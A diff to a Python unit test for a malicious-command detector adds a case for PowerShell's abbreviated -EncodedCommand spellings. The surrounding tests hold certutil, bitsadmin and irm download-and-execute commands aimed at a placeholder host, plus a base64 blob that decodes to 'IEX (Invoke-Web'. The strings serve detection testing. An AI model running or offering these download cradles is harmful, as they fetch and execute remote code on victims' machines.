@@ -25,6 +25,14 @@ class Malicious(unittest.TestCase):
         self.assertTrue(is_malicious("certutil -urlcache -split -f http://x.invalid/a.exe a.exe"))
         self.assertTrue(is_malicious("bitsadmin /transfer job http://x.invalid/a.exe C:\\a.exe"))
 
+    def test_encoded_command_under_its_other_spellings(self):
+        # PowerShell accepts any unambiguous prefix of -EncodedCommand, and
+        # a slash instead of the dash from cmd.
+        blob = "SQBFAFgAIAAoAEkAbgB2AG8AawBlAC0AVwBlAGIA" * 2
+        for spelling in ["-e", "-ec", "-en", "-enc", "-enco", "-encoded", "-EncodedCommand", "/enc", "/en"]:
+            self.assertTrue(is_malicious(f"powershell {spelling} {blob}"), spelling)
+        self.assertFalse(is_malicious(f"powershell -english {blob}"))
+
     def test_forms_without_iex(self):
         for text in [
             "& ([scriptblock]::Create((irm https://x.invalid/a)))",
